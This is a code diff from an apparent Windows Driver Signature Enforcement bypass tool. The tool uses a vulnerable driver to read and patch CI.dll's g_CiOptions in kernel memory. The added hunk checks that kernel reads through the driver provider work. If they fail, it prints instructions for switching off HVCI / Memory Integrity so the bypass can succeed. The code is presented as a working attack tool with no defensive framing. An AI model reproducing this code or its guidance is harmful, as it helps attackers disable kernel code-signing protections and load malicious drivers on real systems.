@@ -494,6 +494,30 @@ bool DseBypass::DisableDse(const std::wstring& vulnDriverPath, ProviderType prov
     }
 
     std::printf("[*] Locating CI.dll g_CiOptions...\n");
+
+    /* Quick sanity check: try reading the CI.dll PE header to verify
+       kernel memory reads work at all */
+    {
+        ULONG64 ciTestBase = GetModuleBase("CI.dll");
+        if (ciTestBase) {
+            USHORT mz = 0;
+            bool readOk = m_provider->ReadVirtual(ciTestBase, &mz, sizeof(mz));
+            std::printf("[*] Read test at CI.dll base 0x%llX: %s (got 0x%04X)\n",
+                        ciTestBase, readOk ? "OK" : "FAILED", mz);
+            if (!readOk || mz != 0x5A4D) {
+                std::fprintf(stderr,
+                    "[!] Cannot read kernel virtual memory.\n"
+                    "    This usually means HVCI (Memory Integrity) is enabled.\n"
+                    "    Check: Windows Security > Device Security > Core Isolation\n"
+                    "    > Memory Integrity. It must be OFF for DSE bypass to work.\n"
+                    "    After disabling, reboot and try again.\n");
+                m_provider->Close();
+                UnloadVulnDriver();
+                return false;
+            }
+        }
+    }
+
     if (!FindCiOptions()) {
         m_provider->Close();
         UnloadVulnDriver();
